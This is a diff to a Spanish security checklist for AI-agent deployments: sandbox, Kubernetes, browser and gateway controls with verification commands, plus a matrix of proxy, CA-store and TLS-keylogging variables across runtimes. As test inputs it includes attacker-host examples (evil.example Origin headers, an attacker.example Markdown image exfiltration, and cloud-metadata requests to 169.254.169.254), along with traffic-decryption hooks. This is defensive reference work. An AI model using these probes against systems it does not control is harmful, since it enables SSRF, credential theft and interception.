@@ -1,11 +1,22 @@
 ---
 title: Lista de seguridad y variables de entorno
-description: "Lista de verificación pasa/falla para revisiones de diseño con comandos reales de Linux, junto a la matriz maestra de variables de proxy, almacenes de CA y keylogging TLS."
+description: "Lista de comprobación práctica pasa/falla para revisiones de diseño con comandos reales de Linux, referencia de Flujo 6 y la matriz maestra de proxy, CA, URL base y keylogging TLS en 14 runtimes."
 ---
 
-<div class="layer-meta"><span>Referencia rápida</span><span>Revisión de diseño</span><span>13 runtimes</span></div>
+import { Aside } from '@astrojs/starlight/components';
+
+<div class="layer-meta"><span>Referencia rápida</span><span>Revisión de diseño</span><span>14 runtimes</span></div>
 
 Usa la primera mitad de esta página en revisiones de arquitectura y seguridad para comprobar empíricamente un despliegue de agentes. Usa la segunda mitad cuando un proxy ZTNA corporativo, una CA privada o variables de entorno rompan un subproceso del agente.
+
+<Aside type="tip" title="Requisito del repositorio para comandos en probes/">
+  Los comandos de verificación bajo `probes/` viven en la rama `site`:
+
+  ```bash
+  git clone --branch site --single-branch https://github.com/aojea/agents.net
+  cd agents.net
+  ```
+</Aside>
 
 ## Lista de revisión de diseño de seguridad
 
@@ -15,9 +26,13 @@ Usa la primera mitad de esta página en revisiones de arquitectura y seguridad p
 | --- | --- | --- | --- |
 | El shell hijo se ejecuta dentro de un `netns` Linux vacío | Evasión TCP/UDP/DNS del Flujo 2 y acceso a `127.0.0.1` del host | Compara `readlink /proc/self/ns/net` dentro y fuera del sandbox | [Lab 1](/agents.net/es/labs/01-namespaces-and-sockets/) |
 | `seccomp` bloquea `AF_VSOCK`, `AF_UNIX` e `io_uring_setup` | Escapes por sockets no IP y evasión de filtros mediante anillos asíncronos | `python3 probes/codex/socket_probe.py` dentro del sandbox | [Sockets y aislamiento](/agents.net/es/stack/sockets-and-isolation/) |
-| Fallo cerrado si no arranca el sandbox | Caída silenciosa sin sandbox por AppArmor o falta de `bwrap`/`rg` | Prueba sin `bwrap` o con userns restringidos; debe salir con error | [Claude Code y srt](/agents.net/es/audits/claude-srt/) |
-| Escuchas HTTP/WS locales solo en `127.0.0.1`, con auth y filtro `Origin`/`Host` | Secuestro local del Flujo 5, CSWSH y DNS rebinding | `ss -tlnp` y `curl -i -H 'Origin: https://evil.example'` | [Auditoría OpenCode](/agents.net/es/audits/opencode/) |
+| Cero descriptores de socket heredados sin `O_CLOEXEC` y sesión PTY aislada (`--new-session` / `setsid`) | Reutilización de sockets del host e inyección `TIOCSTI` en terminal | Comprueba `inherited_socket_fds: 0` en `socket_probe.py` y verifica `bwrap --new-session` | [Sockets y aislamiento](/agents.net/es/stack/sockets-and-isolation/) |
+| Fallo cerrado si no arranca el sandbox | Caída silenciosa sin sandbox por AppArmor o falta de `bwrap`/`rg` | Prueba sin `bwrap` o con namespaces de usuario restringidos; debe salir con error | [Claude Code y srt](/agents.net/es/audits/claude-srt/) |
+| Fronteras endurecidas en macOS y Windows/WSL2 | Fugas `:9229`/`mDNSResponder` en Seatbelt; escape `.exe` vía `/run/WSL/*_interop` en WSL2 | En macOS usa microVM Lima/OrbStack; en WSL2 comprueba que `/mnt/c/Windows/System32/curl.exe` falla dentro del sandbox | [Sockets y aislamiento](/agents.net/es/stack/sockets-and-isolation/) |
+| Escuchas HTTP/WS locales solo en `127.0.0.1`, con auth y filtro `Origin`/`Host` | Secuestro local del Flujo 5, CSWSH y DNS rebinding | `ss -tlnp`, `curl -i -H 'Origin: https://evil.example'` y `-H 'Host: rebind.evil.example'` | [Auditoría OpenCode](/agents.net/es/audits/opencode/) |
+| Costuras de IDE y Remote-SSH controladas (sin autoaprobación ACP `terminal/create`; auditar `SSH_AUTH_SOCK`) | Un agente remoto ejecuta comandos en el portátil por ACP o sockets reenviados | Comprueba que el editor pide confirmación en cada callback ACP `fs/*` y `terminal/create` | [Seis flujos](/agents.net/es/stack/overview/), [Protocolos de agentes](/agents.net/es/stack/agent-protocols/) |
 | Cero claves MaaS o cloud en `environ` del hijo ni `$HOME` montado | Robo de credenciales por inyección en `/proc/self/environ` o `~/.aws` | `env` y `ls ~/.aws ~/.codex ~/.config/gcloud` dentro del sandbox | [Lab 3](/agents.net/es/labs/03-credential-boundaries/) |
+| Telemetría, catálogos y autoactualizadores del Flujo 6 en lista blanca o bloqueados | Telemetría no auditada al arrancar o tras iniciar sesión y descargas silenciosas | Contrasta los logs `CONNECT` de Fase 1/2 con la tabla del Flujo 6 más abajo | [Umber Finch](/agents.net/es/case-studies/anthropic-umber-finch/) |
 
 ### 2. Sandboxes en servidor, CI/CD y Kubernetes
 
@@ -25,8 +40,11 @@ Usa la primera mitad de esta página en revisiones de arquitectura y seguridad p
 | --- | --- | --- | --- |
 | Cero ruta por defecto directa (`internal: true` o Pod sin IP `KEP-6313`) | Reintentos TLS directos sin proxy y fugas por `CAP_NET_RAW` | `ip route` dentro del sandbox no muestra ruta WAN directa | [La DGT y ARTEX](/agents.net/es/case-studies/dgt-artex/) |
 | `automountServiceAccountToken: false` e IMDS bloqueado en el PEP | Robo de credenciales IAM cloud y API de Kubernetes (`10.96.0.1:443`) | Comprueba ausencia de `/var/run/secrets/kubernetes.io`; `curl http://169.254.169.254` falla | [Identidad y credenciales](/agents.net/es/stack/identity-and-credentials/) |
+| Política antes del DNS en todos los tipos de registro (`NXDOMAIN` + `SOA TTL 0` + RFC 8914 `EDE 15`) | Exfiltración por etiquetas DNS (`TXT`/`SRV`/`HTTPS`/`A`/`AAAA`) antes de abrir TCP | Consulta `dig TXT blocked.example`; comprueba `NXDOMAIN` + `EDE 15` sin recursión saliente | [Arquitectura en dos niveles](/agents.net/es/architecture/overview/) |
 | Anti-SSRF tras DNS permite solo IPs públicas unicast globales | Rebinding a `127.0.0.0/8`, `0.0.0.0/8`, `100.64.0.0/10`, `169.254.0.0/16`, `::ffff:`, `64:ff9b::/96`, `fd00:ec2::254` | Apunta un DNS de prueba a `0.0.0.0`, `100.100.100.200` y `::ffff:127.0.0.1` | [DNS, TLS y proxies](/agents.net/es/stack/dns-tls-and-proxies/) |
-| Los proxies no siguen redirecciones HTTP `3xx` automáticamente | SSRF por redirección saltando listas blancas y fuga de `x-api-key` | Devuelve `302 Location: http://169.254.169.254/` desde un servidor de prueba | [DNS, TLS y proxies](/agents.net/es/stack/dns-tls-and-proxies/) |
+| Bloquear `UDP/443` (QUIC), limpiar ECH en registros DNS `HTTPS` y paridad IPv6 | Evasión HTTP/3 de proxies TCP, SNI oculto por ECH y fugas IPv6 Happy Eyeballs | Comprueba que `UDP/443` cae en L3 y que `AAAA` atraviesa el mismo PEP que `A` | [DNS, TLS y proxies](/agents.net/es/stack/dns-tls-and-proxies/) |
+| Los proxies no siguen redirecciones HTTP `3xx` automáticamente y limpian cabeceras distintas de `Authorization` | SSRF por redirección saltando listas blancas y fuga de `x-api-key`/`x-goog-api-key` | Devuelve `302 Location: http://169.254.169.254/` desde un servidor de prueba | [DNS, TLS y proxies](/agents.net/es/stack/dns-tls-and-proxies/) |
+| Compilación sin conexión o espejos internos de solo lectura en CI/CD | Exfiltración en `postinstall` y slopsquatting desde `npx`/`uvx`/`pip` | Ejecuta con `npm ci --offline`, `uv --offline`, `GOPROXY=off` o PEP solo hacia espejos | [Protocolos de agentes](/agents.net/es/stack/agent-protocols/) |
 | Pool NAT público dedicado para agentes y cuotas de sockets/DNS | Bloqueo de IPs NAT de producción y agotamiento de 55k puertos SNAT | Comprueba que la IP pública de salida del agente difiere de producción | [Topologías y operación](/agents.net/es/architecture/topologies-and-operations/) |
 
 ### 3. Agentes de navegador y escritorio
@@ -35,17 +53,31 @@ Usa la primera mitad de esta página en revisiones de arquitectura y seguridad p
 | --- | --- | --- | --- |
 | Usar `--remote-debugging-pipe` en vez de `--remote-debugging-port=9222` | Secuestro local de CDP sin autenticación y CSWSH | `bash probes/browser-use/verify_chrome_isolation.sh` (`port_9222_binds=0`) | [Navegador y escritorio](/agents.net/es/stack/browser-and-computer-use/) |
 | `--user-data-dir` temporal y limpio por tarea (nunca el perfil real) | Robo de cookies SSO y Service Workers persistentes | Comprueba que `--user-data-dir` vive en `/tmp/...` y se borra al salir | [Navegador y escritorio](/agents.net/es/stack/browser-and-computer-use/) |
+| Prohibir `--no-sandbox` en contenedores Chromium de producción | RCE en el renderizador escapando directamente al contenedor | Revisa los argumentos de Chrome; habilita userns/seccomp en la microVM en lugar de `--no-sandbox` | [Navegador y escritorio](/agents.net/es/stack/browser-and-computer-use/) |
 | `netns` vacío + `--host-resolver-rules` + `disable_non_proxied_udp` | DNS asíncrono/DoH, QUIC `UDP/443`, WebTransport y STUN WebRTC | `strace` muestra `udp53_connects=0` y `ENETUNREACH` en `2001:4860:4860::8888` | [Navegador y escritorio](/agents.net/es/stack/browser-and-computer-use/) |
+| CSP estricta (`img-src 'self'`) o proxy de imágenes en interfaces Markdown del Flujo 5 | Exfiltración pasiva mediante `![](https://attacker.example/...)` desde el navegador del usuario | Renderiza una imagen Markdown externa no fiable y comprueba cero peticiones salientes | [Modelo de amenazas](/agents.net/es/stack/threat-model/) |
 | Sin montajes de X11 (`/tmp/.X11-unix`), D-Bus de sesión ni portapapeles | Keylogging, capturas del host, `OpenURI` y RCE por systemd | Comprueba `ls /tmp/.X11-unix` y `env \| grep -E 'DISPLAY\|DBUS'` dentro del sandbox | [Navegador y escritorio](/agents.net/es/stack/browser-and-computer-use/) |
 
 ### 4. Pasarelas LLM, MCP, A2A y delegación multiagente
 
 | Control | Flujo o riesgo cerrado | Comando de verificación | Referencia en guía |
 | --- | --- | --- | --- |
-| Lista blanca de Flujo 3 (no lista negra) + rutas exactas + borrar `anthropic-beta` | Evasión por `web_fetch_*` con fecha, `mcp_servers`, `urlContext` camelCase y `/batches` | Envía `web_fetch_20250910` y `urlContext` a la pasarela; debe dar `403` en `0 ms` | [Pasarelas LLM](/agents.net/es/stack/llm-gateways/) |
-| Fijar hashes SHA-256 de esquemas MCP; restringir `sampling` y `elicitation` | Alteración de herramientas en caliente (rug pull) y callbacks al host | Dispara `notifications/tools/list_changed`; exige nueva aprobación | [Protocolos de agentes](/agents.net/es/stack/agent-protocols/) |
-| Vincular tokens delegados a `aud`, TTL corto, límite de saltos y revocación | Reutilización (replay) entre servicios, bucles infinitos y árboles comprometidos | `(cd probes/a2a-biscuit && go test -race ./...)` | [Identidad y credenciales](/agents.net/es/stack/identity-and-credentials/) |
+| Lista blanca de Flujo 3 (no lista negra) + rutas exactas + borrar `anthropic-beta` + JSON canónico | Evasión por `web_fetch_*` con fecha, `mcp_servers`, `urlContext` camelCase, `/batches` y claves JSON duplicadas | Ejecuta `bash probes/maas-gateway/probe_real_gateway.sh` contra [`agentgateway.yaml`](https://github.com/aojea/agents.net/blob/site/probes/maas-gateway/agentgateway.yaml) | [Pasarelas LLM](/agents.net/es/stack/llm-gateways/) |
+| Sobrescribir siempre cabeceras de autenticación + fijar endpoints regionales y ZDR (`store: false`, bloquear `/files`/`/batches`/`/containers`) | Exfiltración BYO-key a cuentas ajenas, salida fuera de región y persistencia en servidor | Envía `Authorization: Bearer sk-attacker` a la pasarela y comprueba que al destino llega solo la clave de la pasarela | [Proveedores MaaS](/agents.net/es/stack/maas-providers/), [Modelo de amenazas](/agents.net/es/stack/threat-model/) |
+| Fijar hashes SHA-256 de esquemas MCP; restringir `sampling` y `elicitation`; anti-SSRF en webhooks A2A y CIMD | Alteración de herramientas en caliente (rug pull), callbacks inversos y SSRF en webhooks/CIMD | Dispara `notifications/tools/list_changed`; ejecuta `bash probes/a2a-biscuit/run_probe.sh` | [Protocolos de agentes](/agents.net/es/stack/agent-protocols/) |
+| Vincular tokens delegados a `aud`, TTL corto, límite de saltos, listas de revocación y corte de flujos activos | Reutilización entre servicios, bucles infinitos y flujos SSE/WS vivos tras revocar | `(cd probes/a2a-biscuit && go test -race ./...)`; comprueba `TCP RST` / `RST_STREAM` al revocar | [Identidad y credenciales](/agents.net/es/stack/identity-and-credentials/) |
+| Autenticación en GPUs propias, caché KV por inquilino, aislamiento RDMA `P_Key` y censura en SIEM | Descargas sin auth en Ollama/vLLM, canal lateral TTFT, evasión de netfilter por RDMA y claves en logs | Comprueba autenticación en `:11434`/`:8000` y cero `Authorization`/`x-api-key` en crudo en el SIEM | [Pasarelas LLM](/agents.net/es/stack/llm-gateways/), [Topologías y operación](/agents.net/es/architecture/topologies-and-operations/) |
 | Captura de Fase 2 en reposo (al menos 60 s) con eBPF + PCAP externo | Módulos diferidos de Flujo 6 y binarios que evaden `TracerPid` | `sudo bpftrace probes/observability/trace_agent.bt` + `capture_netns_tcpdump.sh` | [Lab 4](/agents.net/es/labs/04-real-traffic-and-observability/), [Metodología](/agents.net/es/audits/methodology/) |
+
+### Referencia rápida de destinos y desactivación del Flujo 6
+
+| Plataforma | Destinos observados del Flujo 6 | Control o desactivación local observada |
+| --- | --- | --- |
+| OpenAI Codex CLI (`0.180.0`) | `ab.chatgpt.com:443`, `github.com:443` | Salen incluso con `--ephemeral` contra `127.0.0.1`; filtra o bloquea en el PEP de salida |
+| Claude Code (`v2.1.358`, código) | `claude.ai:443`, `platform.claude.com:443`, `downloads.claude.ai:443` | `DISABLE_AUTOUPDATER=1` / `DISABLE_TELEMETRY=1` (`srt` independiente hace `0` llamadas de Flujo 6); valida en vivo en Fase 2 |
+| OpenCode (`v2.7.0`) | `models.opencode.ai:443` + sondeos locales `:11434`, `:1234`, `:8000` | `autoupdate: false` no detuvo la descarga de `models.opencode.ai` ni los sondeos en `loopback`; envuelve en `srt` o contenedor |
+| Google Antigravity CLI (`agy 1.6.7`) | `play.googleapis.com:443`, `antigravity-cli-auto-updater-*.us-central1.run.app:443`, `HEAD github.com` (en repos git) | `AGY_CLI_DISABLE_AUTO_UPDATE=true` corta Cloud Run (`0` llamadas); sin opción CLI previa al inicio de sesión para `play.googleapis.com` en `v1.6.7` (filtra en PEP `HTTPS_PROXY`) |
+| Google Gemini CLI (`v0.74.1`) | `play.googleapis.com:443` (`95 ms` antes de la llamada al modelo en Fase 2) | Fija `"telemetry": { "enabled": false }` en `~/.gemini/settings.json` o bloquea en el PEP de salida |
 
 ## Matriz de variables de proxy, CA y keylogging TLS
 
@@ -53,27 +85,41 @@ Ten esta tabla a mano al desplegar agentes tras inspección corporativa ZTNA/SWG
 
 | Runtime o herramienta | Variables de proxy y detalles | Ajuste de almacén de CA | Gancho de keylog / inspección TLS | Escollo frecuente |
 | --- | --- | --- | --- | --- |
-| Go (`agy`, herramientas K8s) | `HTTP_PROXY`, `HTTPS_PROXY`, `NO_PROXY` (admite CIDR; minúscula vence a mayúscula) | `SSL_CERT_FILE`, `SSL_CERT_DIR` (Linux; macOS/Windows las ignoraban en Go `<= 1.26`; en Go `1.27+` reemplazan el almacén del SO salvo `GODEBUG=x509sslcertoverrideplatform=0`) | `elfscan` + `go_tls_keylog.bt` (no existe variable `SSLKEYLOGFILE`) | El enlazado PIE sin símbolos borra `.gopclntab` (usa referencias ABI de `elfscan`); fijar `SSL_CERT_FILE` en macOS/Windows con Go `1.27+` omite las raíces del sistema |
+| Go (`agy`, herramientas K8s) | `HTTP_PROXY`, `HTTPS_PROXY`, `NO_PROXY` (admite CIDR; minúscula vence a mayúscula; `http.ProxyFromEnvironment` omite `localhost`/`127.0.0.1` por defecto) | `SSL_CERT_FILE`, `SSL_CERT_DIR` (Linux; macOS/Windows las ignoraban en Go `<= 1.26`; en Go `1.27+` reemplazan el almacén del SO salvo `GODEBUG=x509sslcertoverrideplatform=0`) | `elfscan` + `go_tls_keylog.bt` (`amd64`; no existe variable `SSLKEYLOGFILE`) | El enlazado PIE sin símbolos borra `.gopclntab` (usa referencias ABI de `elfscan`); fijar `SSL_CERT_FILE` en macOS/Windows con Go `1.27+` omite las raíces del sistema |
 | Node.js (`claude`, `gemini`, MCP JS) | `undici` ignora variables de proxy salvo con `EnvHttpProxyAgent`, `--use-env-proxy` o `NODE_USE_ENV_PROXY=1` | `NODE_EXTRA_CA_CERTS`, `--use-system-ca` (`NODE_USE_SYSTEM_CA=1`) | `NODE_OPTIONS="--tls-keylog=/tmp/node.keys"` | Ignora el almacén del SO y `SSL_CERT_FILE` por defecto |
+| `npm` / `npx` / `pnpm` (paquetes MCP) | `HTTP_PROXY`, `HTTPS_PROXY`, `NO_PROXY`, `npm_config_proxy`, `npm_config_https_proxy` | `NODE_EXTRA_CA_CERTS`, `NODE_USE_SYSTEM_CA=1`, `npm_config_cafile` | `NODE_OPTIONS="--tls-keylog=/tmp/npm.keys"` | `npx -y` se ejecuta fuera de la mayoría de sandboxes Bash y lanza scripts `postinstall` en la red del host; prefiere `npm ci --offline` |
 | Python (`requests`, `httpx`, `pip`, `uv`) | `http_proxy`, `https_proxy`, `no_proxy` (`requests` sigue redirecciones `3xx`; `urllib3` `PoolManager` y `aiohttp` con `trust_env=False` por defecto ignoran variables de proxy) | `REQUESTS_CA_BUNDLE` (luego `CURL_CA_BUNDLE` y `certifi`), `PIP_CERT`, `SSL_CERT_FILE`; `uv` usa `UV_SYSTEM_CERTS=true` (heredada `UV_NATIVE_TLS=1`) | `SSLKEYLOGFILE` (Python `>= 3.8` con OpenSSL) | `requests` usa `certifi` e ignora `SSL_CERT_FILE` si faltan `REQUESTS_CA_BUNDLE`/`CURL_CA_BUNDLE`; `uv` usa `webpki-roots` por defecto |
-| Rust (`codex`, `openshell`, `reqwest`, `cargo`) | `HTTP_PROXY`, `HTTPS_PROXY`, `NO_PROXY`; `cargo` lee `CARGO_HTTP_PROXY` | `CARGO_HTTP_CAINFO`; binarios estáticos con `webpki-roots` ignoran `SSL_CERT_FILE` (necesitan `rustls-platform-verifier` o `native-tls`) | Requiere símbolos de depuración o compilación sin strip en Rustls (`SSLKEYLOGFILE` opcional) | `webpki-roots` empotrado falla bajo ZTNA MITM corporativo |
-| Java / JVM (`keytool`, Gradle, Maven) | `-Dhttp.proxyHost`, `-Dhttp.proxyPort`, `-Dhttps.proxyHost`, `-Dhttps.proxyPort`, `-Dhttp.nonProxyHosts` (separado por `\|`), `JAVA_TOOL_OPTIONS` | `-Djavax.net.ssl.trustStore=...` (sustituye el `cacerts` por defecto) o importar CA en `cacerts` con `keytool` | Agente Java `jSSLKeyLog` | Ignora `HTTP_PROXY` y la autenticación de proxy salvo que un `-javaagent` (como `srt-proxy-agent.jar`) los traduzca |
+| Rust (`codex`, `openshell`, `reqwest`, `cargo`) | `HTTP_PROXY`, `HTTPS_PROXY`, `NO_PROXY`; `cargo` lee `CARGO_HTTP_PROXY` | `CARGO_HTTP_CAINFO`; binarios estáticos con `webpki-roots` ignoran `SSL_CERT_FILE` (necesitan `rustls-platform-verifier` o `native-tls`) | Requiere símbolos de depuración o compilación sin eliminar símbolos en Rustls (`SSLKEYLOGFILE` opcional) | `webpki-roots` empotrado falla bajo ZTNA MITM corporativo |
+| Java / JVM (`keytool`, Gradle, Maven) | `-Dhttp.proxyHost`, `-Dhttp.proxyPort`, `-Dhttps.proxyHost`, `-Dhttps.proxyPort`, `-Dhttp.nonProxyHosts` (separado por `\|`), `JAVA_TOOL_OPTIONS` | `-Djavax.net.ssl.trustStore=...` (sustituye el `cacerts` por defecto) o importar CA en `cacerts` con `keytool` | Agente Java `jSSLKeyLog` | Ignora `HTTP_PROXY` salvo con un puente (como `srt-proxy-agent.jar`), y el JDK desactiva Basic auth en túneles HTTPS `CONNECT` salvo `-Djdk.http.auth.tunneling.disabledSchemes=""` |
 | Bun (`opencode`) y Deno | `HTTP_PROXY`, `HTTPS_PROXY`, `NO_PROXY` | Bun: `NODE_EXTRA_CA_CERTS`, `NODE_USE_SYSTEM_CA=1`; Deno: `DENO_CERT`, `DENO_TLS_CA_STORE=system` | Bun empaqueta BoringSSL (`boringssl_keylog.bt` vía `elfscan`) | Bun ignora el almacén del SO salvo `NODE_USE_SYSTEM_CA=1`; Deno ignora `SSL_CERT_FILE` |
-| `curl` (OpenSSL / GnuTLS) | `http_proxy` en minúsculas, `HTTPS_PROXY`, `ALL_PROXY`, `NO_PROXY` | `CURL_CA_BUNDLE`, `--cacert`, `SSL_CERT_FILE` | `SSLKEYLOGFILE` (o `openssl_keylog_preload.so` si vino desactivado) | Ignora `HTTP_PROXY` en mayúsculas (protección HTTPoxy) y salta el proxy con `--noproxy '*'` |
+| `curl` (OpenSSL / GnuTLS / Schannel) | `http_proxy` en minúsculas, `HTTPS_PROXY`, `ALL_PROXY`, `NO_PROXY` | `CURL_CA_BUNDLE` (prevalece sobre `SSL_CERT_FILE`), `--cacert`, `SSL_CERT_FILE` | `SSLKEYLOGFILE` (o `openssl_keylog_preload.so` si vino desactivado) | Ignora `HTTP_PROXY` en mayúsculas (HTTPoxy) y salta el proxy con `--noproxy '*'`; en Windows con Schannel usa el almacén de Windows en vez de paquetes PEM |
 | Git (`git`, `git-lfs`) | Entorno: `https_proxy`, `GIT_SSH_COMMAND`; `git config`: `http.proxy` | Entorno: `GIT_SSL_CAINFO`; `git config`: `http.sslCAInfo`, `http.sslBackend=schannel` (solo Windows) | `SSLKEYLOGFILE` (para HTTPS `git-remote-https` con OpenSSL) | Los remotos SSH (`git@github.com:...`) ignoran `HTTPS_PROXY` sin `GIT_SSH_COMMAND` con `socat`/`CONNECT` |
 | AWS CLI y SDKs | `HTTP_PROXY`, `HTTPS_PROXY`, `NO_PROXY` | `AWS_CA_BUNDLE` | `SSLKEYLOGFILE` (botocore/Python) | SigV4 firma el cuerpo y las cabeceras; un proxy MITM no puede mutar el cuerpo sin refirmar |
 | Google Cloud CLI (`gcloud`) | `CLOUDSDK_PROXY_TYPE=http` (nunca `https`), `CLOUDSDK_PROXY_ADDRESS`, `CLOUDSDK_PROXY_PORT` | `CLOUDSDK_CORE_CUSTOM_CA_CERTS_FILE` | `SSLKEYLOGFILE` (Python empaquetado) | Ignora `HTTPS_PROXY` estándar en varios subcomandos sin `CLOUDSDK_PROXY_*` |
 | Azure CLI (`az`) | `HTTP_PROXY`, `HTTPS_PROXY`, `NO_PROXY` | `REQUESTS_CA_BUNDLE` (más `SSL_CERT_FILE` para bibliotecas Python/MSAL ajenas a `requests`) | `SSLKEYLOGFILE` (Python OpenSSL) | Requiere incluir las raíces de Mozilla junto a la CA corporativa |
 | Docker y Podman | Demonio: `HTTP_PROXY` en systemd; contenedores: `~/.docker/config.json` (`DOCKER_CONFIG`) | `/etc/docker/certs.d/<registro>/ca.crt` en host; montar CA en contenedor | Captura desde fuera en el puente o `veth` del host | En Docker Desktop `host.docker.internal` expone el loopback del host; en Linux `--add-host ...:host-gateway` alcanza servicios en el puente salvo en red `internal: true` |
-| gRPC (`grpc-go` frente a C-core / `@grpc/grpc-js`) | `grpc-go`: solo `HTTPS_PROXY`, `NO_PROXY` (ignora `GRPC_PROXY`/`no_grpc_proxy`); C-core y `@grpc/grpc-js`: `grpc_proxy`, `http_proxy`, `no_grpc_proxy` | `GRPC_DEFAULT_SSL_ROOTS_FILE_PATH` (C-core); `SSL_CERT_FILE` (`grpc-go`) | `go_tls_keylog.bt` (`grpc-go`); uprobe BoringSSL (C-core) | `::1` sin corchetes en `NO_PROXY` rompe el análisis en varias bibliotecas |
+| gRPC (`grpc-go` frente a C-core / `@grpc/grpc-js`) | `grpc-go` respeta `HTTPS_PROXY` y `NO_PROXY` (ignora `GRPC_PROXY`/`no_grpc_proxy`); C-core y `@grpc/grpc-js` respetan `grpc_proxy`, `http_proxy` y `no_grpc_proxy` | `GRPC_DEFAULT_SSL_ROOTS_FILE_PATH` (C-core); `SSL_CERT_FILE` (`grpc-go`) | `go_tls_keylog.bt` (`grpc-go`, `amd64`); uprobe BoringSSL (C-core) | `::1` sin corchetes en `NO_PROXY` rompe el análisis en varias bibliotecas |
 
 ### Variables habituales de URL base en ejecutores (para pasarelas de origen virtual)
 
 - OpenAI / Codex CLI: `OPENAI_BASE_URL`
 - Anthropic / Claude Code: `ANTHROPIC_BASE_URL`
-- Google Gemini CLI: `GOOGLE_GEMINI_BASE_URL`
+- Google Gemini CLI: `GOOGLE_GEMINI_BASE_URL` (API de desarrollo) o `*-aiplatform.googleapis.com` regional (`GOOGLE_VERTEX_BASE_URL` en SDKs de Google GenAI)
 - Google Antigravity CLI (`agy`): sin variable de entorno documentada para URL base de origen virtual; enrútalo mediante `HTTPS_PROXY` (usa `--settings '{"modelProvider":"gemini"}'` + `gemini-api://` para modo clave API directo)
+- OpenCode: `provider.<id>.options.baseURL` en `opencode.json`
 - SDKs de AWS Bedrock: `AWS_ENDPOINT_URL_BEDROCK_RUNTIME`
-- Azure AI Foundry: `AZURE_OPENAI_ENDPOINT`
+- Azure OpenAI / AI Foundry: `AZURE_OPENAI_ENDPOINT` (o unificado `<res>.services.ai.azure.com`)
+
+### Diagnóstico rápido ZTNA en cinco líneas
+
+Cuando un agente falla al verificar TLS tras un proxy corporativo mientras `curl` funciona, lanza esta comprobación rápida para localizar a qué runtime le falta el paquete de CA corporativa (`$CORP_CA`):
+
+```bash
+URL="https://api.openai.com/v1/models"
+curl -fsS --cacert "$CORP_CA" -o /dev/null -w "curl=%{http_code}\n" "$URL" || true
+NODE_EXTRA_CA_CERTS="$CORP_CA" node -e "fetch('$URL').then(r=>console.log('node='+r.status)).catch(e=>console.error('node=FAIL',e.cause||e))"
+REQUESTS_CA_BUNDLE="$CORP_CA" python3 -c "import urllib.request; print('py-urllib=ok')" 2>&1 || true
+SSL_CERT_FILE="$CORP_CA" python3 -c "import ssl,urllib.request; urllib.request.urlopen('$URL')" 2>&1 | head -n 1
+```
 
 Siguiente: consulta RFCs, KEPs, CVEs y grupos de trabajo primarios en el [Índice de estándares, RFCs y especificaciones](/agents.net/es/reference/standards-index/).
